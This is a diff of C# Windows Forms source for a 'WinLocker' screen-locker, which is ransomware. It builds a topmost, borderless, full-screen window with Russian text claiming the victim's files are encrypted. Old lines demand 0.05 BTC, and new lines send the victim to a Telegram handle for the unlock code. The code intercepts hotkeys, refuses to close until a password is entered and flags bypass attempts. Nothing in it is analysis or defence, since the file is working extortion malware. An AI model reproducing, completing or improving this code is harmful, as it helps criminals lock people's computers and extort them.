@@ -1,6 +1,5 @@
 using System;
 using System.Drawing;
-using System.Runtime.InteropServices;
 using System.Windows.Forms;
 
 namespace WinLocker;
@@ -10,138 +9,108 @@ class LockerForm : Form
     readonly TextBox _input;
     readonly Label   _warn;
     readonly string  _host = Environment.MachineName;
-
-    [DllImport("user32.dll")] static extern bool BlockInput(bool fBlock);
+    readonly Font    _mono = new("Consolas", 10, FontStyle.Regular);
 
     public LockerForm()
     {
         FormBorderStyle = FormBorderStyle.None;
         WindowState     = FormWindowState.Maximized;
         TopMost         = true;
-        BackColor       = Color.FromArgb(0, 51, 153);
+        BackColor       = Color.FromArgb(0, 0, 170);
         ShowInTaskbar   = false;
         StartPosition   = FormStartPosition.Manual;
         Bounds          = Screen.PrimaryScreen.Bounds;
         KeyPreview      = true;
+        DoubleBuffered  = true;
 
         var center = new TableLayoutPanel
         {
-            Dock            = DockStyle.Fill,
-            ColumnCount     = 1,
-            RowCount        = 5,
-            BackColor       = Color.FromArgb(0, 51, 153),
+            Dock        = DockStyle.Fill,
+            ColumnCount = 1,
+            RowCount    = 7,
+            BackColor   = Color.FromArgb(0, 0, 170),
         };
-        center.RowStyles.Add(new RowStyle(SizeType.Percent, 22));
-        center.RowStyles.Add(new RowStyle(SizeType.AutoSize));
-        center.RowStyles.Add(new RowStyle(SizeType.AutoSize));
-        center.RowStyles.Add(new RowStyle(SizeType.AutoSize));
-        center.RowStyles.Add(new RowStyle(SizeType.Percent, 22));
+        for (int i = 0; i < 7; i++) center.RowStyles.Add(new RowStyle(SizeType.Percent, 100f / 7));
 
-        var title = new Label
-        {
-            Text      = "ВАША СИСТЕМА ЗАШИФРОВАНА",
-            ForeColor = Color.White,
-            Font      = new Font("Consolas", 34, FontStyle.Bold),
-            AutoSize  = true,
-            Anchor    = AnchorStyles.None,
-            TextAlign = ContentAlignment.MiddleCenter,
-            Padding   = new Padding(20)
-        };
-        var titleBox = Border(title);
-
-        var ransom = new Label
-        {
-            Text      = "Все файлы зашифрованы.\r\n" +
-                        "Для восстановления переведите 0.05 BTC и введите пароль ниже.\r\n" +
-                        "BTC: bc1q-example-example-example",
-            ForeColor = Color.White,
-            Font      = new Font("Consolas", 14, FontStyle.Regular),
-            AutoSize  = true,
-            Anchor    = AnchorStyles.None,
-            TextAlign = ContentAlignment.MiddleCenter
-        };
+        var title = MakeLabel("ВАШИ ФАЙЛЫ ЗАШИФРОВАНЫ!", Color.White, 14, FontStyle.Bold);
+        var line1 = MakeLabel("zobi pizda, vvedi parol' slyha. za parolem v tg", Color.White, 10, FontStyle.Regular);
+        var line2 = MakeLabel("кто бы получил код, напиши @Xelion (Telegram)", Color.White, 10, FontStyle.Regular);
 
         _input = new TextBox
         {
-            Width      = 420,
-            Font       = new Font("Consolas", 18),
-            PasswordChar = '●',
-            TextAlign  = HorizontalAlignment.Center,
-            Anchor     = AnchorStyles.None,
-            BackColor  = Color.Black,
-            ForeColor  = Color.White,
-            BorderStyle = BorderStyle.FixedSingle
+            Width        = 520,
+            Font         = new Font("Consolas", 14, FontStyle.Bold),
+            PasswordChar = '*',
+            TextAlign    = HorizontalAlignment.Center,
+            BackColor    = Color.White,
+            ForeColor    = Color.Black,
+            BorderStyle  = BorderStyle.FixedSingle,
+            Anchor       = AnchorStyles.None
         };
         _input.KeyDown += OnKey;
 
-        _warn = new Label
-        {
-            Text      = "",
-            ForeColor = Color.Yellow,
-            Font      = new Font("Consolas", 16, FontStyle.Bold),
-            AutoSize  = true,
-            Anchor    = AnchorStyles.None,
-            Visible   = false
-        };
+        var hint = MakeLabel("ВВЕДИТЕ КОД РАЗБЛОКИРОВКИ:", Color.White, 10, FontStyle.Bold);
 
-        center.Controls.Add(new Label(), 0, 0);
-        center.Controls.Add(titleBox,    0, 1);
-        center.Controls.Add(ransom,      0, 2);
-        center.Controls.Add(_input,      0, 3);
-        center.Controls.Add(_warn,       0, 4);
+        _warn = MakeLabel("", Color.Yellow, 12, FontStyle.Bold);
+        _warn.Visible = false;
+        _warn.Text    = "ОБНАРУЖЕНА ПОПЫТКА ОБХОДА СИСТЕМЫ!";
+
+        center.Controls.Add(title, 0, 1);
+        center.Controls.Add(line1, 0, 2);
+        center.Controls.Add(line2, 0, 3);
+        center.Controls.Add(hint,  0, 4);
+        center.Controls.Add(_input,0, 5);
+        center.Controls.Add(_warn, 0, 6);
 
         Controls.Add(center);
 
         var bottom = new Label
         {
-            Text      = _host,
+            Text      = "Current PC: " + _host,
             ForeColor = Color.White,
-            Font      = new Font("Consolas", 12),
+            Font      = _mono,
             Dock      = DockStyle.Bottom,
-            Height    = 40,
-            TextAlign = ContentAlignment.MiddleCenter
+            Height    = 30,
+            TextAlign = ContentAlignment.MiddleLeft,
+            Padding   = new Padding(10, 0, 0, 0)
         };
         Controls.Add(bottom);
+
+        var bottomRight = new Label
+        {
+            Text      = "Enter [Ввод]",
+            ForeColor = Color.White,
+            Font      = _mono,
+            Dock      = DockStyle.Bottom,
+            Height    = 30,
+            TextAlign = ContentAlignment.MiddleRight,
+            Padding   = new Padding(0, 0, 10, 0)
+        };
+        Controls.Add(bottomRight);
 
         Shown += (_, _) =>
         {
             TopMost = true;
             Activate();
             _input.Focus();
-            BlockInput(false); // leave input on so password types; hotkeys still intercepted
         };
     }
 
-    static Control Border(Control inner)
+    static Label MakeLabel(string text, Color fg, float size, FontStyle style) => new()
     {
-        var p = new Panel
-        {
-            AutoSize      = true,
-            BackColor     = Color.Transparent,
-            Padding       = new Padding(2)
-        };
-        inner.Dock = DockStyle.Fill;
-        p.Controls.Add(inner);
-        p.Paint += (s, e) =>
-        {
-            var pen = new Pen(Color.White, 3);
-            e.Graphics.DrawRectangle(pen,
-                1, 1,
-                ((Panel)s).Width - 3,
-                ((Panel)s).Height - 3);
-            pen.Dispose();
-        };
-        return p;
-    }
+        Text      = text,
+        ForeColor = fg,
+        Font      = new Font("Consolas", size, style),
+        AutoSize  = true,
+        Anchor    = AnchorStyles.None,
+        TextAlign = ContentAlignment.MiddleCenter,
+        BackColor = Color.Transparent
+    };
 
-    // swallow ALL hotkeys, raise alarm
     protected override bool ProcessCmdKey(ref Message msg, Keys keyData)
     {
-        // Enter inside textbox -> check password
-        if (keyData == Keys.Enter && _input.Focused)
-            return false;
+        if (keyData == Keys.Enter && _input.Focused) return false;
 
-        // alphanumeric typed into textbox -> allow
         var kc = keyData & Keys.KeyCode;
         if (_input.Focused &&
             (char.IsLetterOrDigit((char)kc) || kc == Keys.Back || kc == Keys.Enter))
@@ -158,7 +127,7 @@ class LockerForm : Form
             e.SuppressKeyPress = true;
             if (_input.Text == Program.PASSWORD)
             {
-                Close();
+                Program.Unlock();
             }
             else
             {
@@ -170,21 +139,22 @@ class LockerForm : Form
 
     void Alarm()
     {
-        _warn.Visible = true;
-        _warn.Text    = "ОБНАРУЖЕНА ПОПЫТКА ОБХОДА СИСТЕМЫ!";
+        _warn.Visible  = true;
         _input.Enabled = false;
-        // any key dismisses
-        KeyDown += (_, _) =>
-        {
-            _warn.Visible  = false;
-            _input.Enabled = true;
-            _input.Focus();
-        };
+        KeyDown += Dismiss;
+    }
+
+    void Dismiss(object sender, KeyEventArgs e)
+    {
+        KeyDown -= Dismiss;
+        _warn.Visible  = false;
+        _input.Enabled = true;
+        _input.Focus();
     }
 
     protected override void OnFormClosing(FormClosingEventArgs e)
     {
-        if (_input.Text != Program.PASSWORD) e.Cancel = true;
+        if (!Program.Unlocked) e.Cancel = true;
         base.OnFormClosing(e);
     }
 }
